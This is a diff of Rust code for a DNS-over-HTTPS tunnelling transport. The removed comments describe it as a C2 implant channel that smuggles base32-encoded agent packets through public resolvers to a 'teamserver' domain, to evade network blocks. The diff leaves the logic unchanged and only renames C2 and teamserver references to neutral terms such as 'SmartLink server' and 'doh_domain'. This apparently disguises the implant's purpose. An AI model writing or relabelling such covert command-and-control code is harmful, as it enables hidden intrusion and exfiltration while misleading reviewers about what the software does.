@@ -1,18 +1,18 @@
 //! DNS-over-HTTPS fallback transport for environments that block direct
-//! HTTP/HTTPS to the C2 teamserver.
+//! HTTP/HTTPS to the SmartLink server.
 //!
 //! # Protocol overview
 //!
-//! C2 packets are encoded as base32 chunks embedded in DNS query names.
+//! Agent packets are encoded as base32 chunks embedded in DNS query names.
 //! A public DoH resolver (Cloudflare or Google) forwards the queries to the
-//! authoritative DNS server for the configured C2 domain, which acts as the
-//! actual teamserver-side handler.
+//! authoritative DNS server for the configured DoH domain, which acts as the
+//! actual server-side handler.
 //!
-//! ## Wire format — uplink (agent → teamserver)
+//! ## Wire format — uplink (agent → server)
 //!
 //! One TXT query per chunk:
 //! ```text
-//! <base32_chunk>.<seq:04x><total:04x>.<session_hex16>.u.<c2_domain>
+//! <base32_chunk>.<seq:04x><total:04x>.<session_hex16>.u.<doh_domain>
 //! ```
 //! - `base32_chunk` — up to [`CHUNK_B32_LEN`] base32 chars (RFC 4648 lowercase)
 //! - `seq` — 0-based chunk sequence number (4 hex chars)
@@ -20,18 +20,17 @@
 //! - `session_hex16` — 16 lowercase hex chars (8 random bytes)
 //! - `u` — direction sentinel for uplink
 //!
-//! ## Wire format — downlink (teamserver → agent)
+//! ## Wire format — downlink (server → agent)
 //!
-//! **Ready poll:** `rdy.<session_hex16>.d.<c2_domain>`
+//! **Ready poll:** `rdy.<session_hex16>.d.<doh_domain>`
 //! - Returns NXDOMAIN while the server is still processing.
 //! - Returns a TXT record `<total_hex:04x>` once the response is ready.
 //!
-//! **Chunk fetch:** `<seq:04x>.<session_hex16>.d.<c2_domain>`
+//! **Chunk fetch:** `<seq:04x>.<session_hex16>.d.<doh_domain>`
 //! - Returns TXT record with base32-encoded chunk data.
 //!
-//! The teamserver-side DNS listener is responsible for reassembling uplink
-//! chunks, processing the C2 packet, and publishing downlink TXT records
-//! (the teamserver-side handler lives in `teamserver/src/listeners/dns/`).
+//! The server-side DNS listener is responsible for reassembling uplink
+//! chunks, processing the agent packet, and publishing downlink TXT records.
 
 use std::net::SocketAddr;
 use std::time::Duration;
@@ -76,22 +75,22 @@ impl DohProvider {
     }
 }
 
-/// DoH transport: encodes C2 packets as DNS queries sent via a public
-/// DoH resolver to the authoritative C2 domain.
+/// DoH transport: encodes agent packets as DNS queries sent via a public
+/// DoH resolver to the authoritative DoH domain.
 #[derive(Debug)]
 pub struct DohTransport {
     client: reqwest::Client,
     provider_url: &'static str,
-    /// Authoritative domain for C2 DNS (e.g. `"c2.example.com"`).
-    c2_domain: String,
+    /// Authoritative domain for DoH DNS (e.g. `"agent.example.com"`).
+    doh_domain: String,
 }
 
 impl DohTransport {
     /// Create a new `DohTransport`.
     ///
-    /// `c2_domain` is the authoritative zone handled by the teamserver's DNS
-    /// listener (e.g. `"c2.example.com"`).
-    pub fn new(c2_domain: String, provider: DohProvider) -> Result<Self, SpecterError> {
+    /// `doh_domain` is the authoritative zone handled by the server's DNS
+    /// listener (e.g. `"agent.example.com"`).
+    pub fn new(doh_domain: String, provider: DohProvider) -> Result<Self, SpecterError> {
         // Pin DoH provider hostnames to their well-known IPs so reqwest never calls
         // the system resolver (getaddrinfo).  On some Windows VMs, Tokio's
         // spawn_blocking for system DNS resolution panics with os error 193
@@ -116,7 +115,7 @@ impl DohTransport {
                 ))
             })?;
 
-        Ok(Self { client, provider_url: provider.url(), c2_domain })
+        Ok(Self { client, provider_url: provider.url(), doh_domain })
     }
 
     /// Send `packet` bytes to the teamserver via DoH and return the response.
@@ -142,9 +141,9 @@ impl DohTransport {
         );
 
         for (seq, chunk) in chunks.iter().enumerate() {
-            let name = format!("{}.{seq:04x}{total:04x}.{session}.u.{}", chunk, self.c2_domain);
+            let name = format!("{}.{seq:04x}{total:04x}.{session}.u.{}", chunk, self.doh_domain);
             trace!(seq, name = %name, "DoH uplink chunk");
-            // NXDOMAIN is expected and non-fatal: the authoritative C2 server
+            // NXDOMAIN is expected and non-fatal: the authoritative server
             // receives the encoded chunk in the query *name* and deliberately
             // returns NXDOMAIN (there is no real DNS record to return).  The chunk
             // was delivered as long as the DoH resolver successfully forwarded the
@@ -152,7 +151,7 @@ impl DohTransport {
             //
             // Resolver-side DNS failures (SERVFAIL, REFUSED, etc.) are treated as
             // transport failures because the query may never have reached the
-            // authoritative C2 server.  HTTP transport errors (connection failure,
+            // authoritative server.  HTTP transport errors (connection failure,
             // timeout, HTTP 4xx/5xx) are also fatal for this chunk.  We retry once
             // to handle transient issues; if the retry also fails we propagate the
             // error so the caller (e.g. FallbackTransport) can switch to an
@@ -193,13 +192,13 @@ impl DohTransport {
 
     /// Poll the ready probe and then fetch all response chunks.
     async fn receive_response(&self, session: &str) -> Result<Vec<u8>, SpecterError> {
-        // Poll `rdy.<session>.d.<c2_domain>` until the server is ready.
+        // Poll `rdy.<session>.d.<doh_domain>` until the server is ready.
         let total = self.poll_ready(session).await?;
 
         // Fetch each chunk in order.
         let mut assembled: Vec<Vec<u8>> = Vec::with_capacity(total);
         for seq in 0..total {
-            let name = format!("{seq:04x}.{session}.d.{}", self.c2_domain);
+            let name = format!("{seq:04x}.{session}.d.{}", self.doh_domain);
             trace!(seq, name = %name, "DoH downlink chunk query");
 
             let records = self.txt_query(&name).await?;
@@ -217,10 +216,10 @@ impl DohTransport {
         Ok(assembled.into_iter().flatten().collect())
     }
 
-    /// Poll `rdy.<session>.d.<c2_domain>` with exponential backoff until the
+    /// Poll `rdy.<session>.d.<doh_domain>` with exponential backoff until the
     /// server publishes the total downlink chunk count.
     async fn poll_ready(&self, session: &str) -> Result<usize, SpecterError> {
-        let name = format!("rdy.{session}.d.{}", self.c2_domain);
+        let name = format!("rdy.{session}.d.{}", self.doh_domain);
         let mut delay = Duration::from_millis(500);
         const MAX_DELAY: Duration = Duration::from_secs(8);
         const MAX_ATTEMPTS: u32 = 20;
@@ -291,12 +290,12 @@ impl DohTransport {
 // ──────────────────────────────────────────────────────────────────────────────
 
 /// Returns `true` when `err` is the intentional NXDOMAIN response from the
-/// authoritative C2 server, confirming that the uplink chunk was delivered.
+/// authoritative server, confirming that the uplink chunk was delivered.
 ///
 /// Only NXDOMAIN (DNS status 3) is treated as a delivery confirmation.
 /// Resolver-side failures such as SERVFAIL (status 2) or REFUSED (status 5)
 /// do NOT confirm delivery — the query may have been dropped before reaching
-/// the authoritative C2 server — and therefore return `false`.
+/// the authoritative server — and therefore return `false`.
 ///
 /// Returns `false` for all HTTP transport errors (connection refused, timeout,
 /// HTTP 4xx/5xx, body read failure) as well.
@@ -387,7 +386,7 @@ fn generate_session_hex() -> String {
 /// Parse TXT record data strings from a DoH JSON API response body.
 ///
 /// Returns `Err` for non-zero DNS status codes or JSON parse failures.
-/// NXDOMAIN (`Status == 3`) is the intentional C2 server response for uplink
+/// NXDOMAIN (`Status == 3`) is the intentional server response for uplink
 /// chunk queries; all other non-zero status codes represent resolver-side
 /// failures that did not necessarily reach the authoritative server.
 /// Returns an empty `Vec` when the answer section is absent (Status 0, no records).
@@ -397,7 +396,7 @@ fn parse_doh_txt_records(body: &str) -> Result<Vec<String>, String> {
         .ok_or_else(|| format!("DoH: missing 'Status' field in response: {body}"))?;
 
     if status == 3 {
-        // NXDOMAIN — the C2 authoritative server intentionally returns NXDOMAIN
+        // NXDOMAIN — the authoritative server intentionally returns NXDOMAIN
         // for uplink chunk queries (there is no real DNS record to return).
         // Use a distinct error message so callers can recognize this as a
         // delivery confirmation and not a resolver-side failure.
@@ -405,7 +404,7 @@ fn parse_doh_txt_records(body: &str) -> Result<Vec<String>, String> {
     } else if status != 0 {
         // Any other non-zero status (SERVFAIL=2, REFUSED=5, NOTIMPL=4, …) is a
         // resolver-side failure.  The query may never have reached the
-        // authoritative C2 server, so the chunk must NOT be treated as delivered.
+        // authoritative server, so the chunk must NOT be treated as delivered.
         return Err(format!("DoH: DNS error status {status}"));
     }
 
@@ -655,7 +654,7 @@ mod tests {
         let body = r#"{
             "Status": 0,
             "Answer": [
-                {"name":"rdy.abc.d.c2.test.","type":16,"TTL":1,"data":"\"0003\""}
+                {"name":"rdy.abc.d.agent.test.","type":16,"TTL":1,"data":"\"0003\""}
             ]
         }"#;
         let records = parse_doh_txt_records(body).unwrap();
@@ -722,7 +721,7 @@ mod tests {
 
     #[test]
     fn doh_transport_constructs_successfully() {
-        let t = DohTransport::new("c2.example.com".to_string(), DohProvider::Cloudflare);
+        let t = DohTransport::new("agent.example.com".to_string(), DohProvider::Cloudflare);
         assert!(t.is_ok());
     }
 
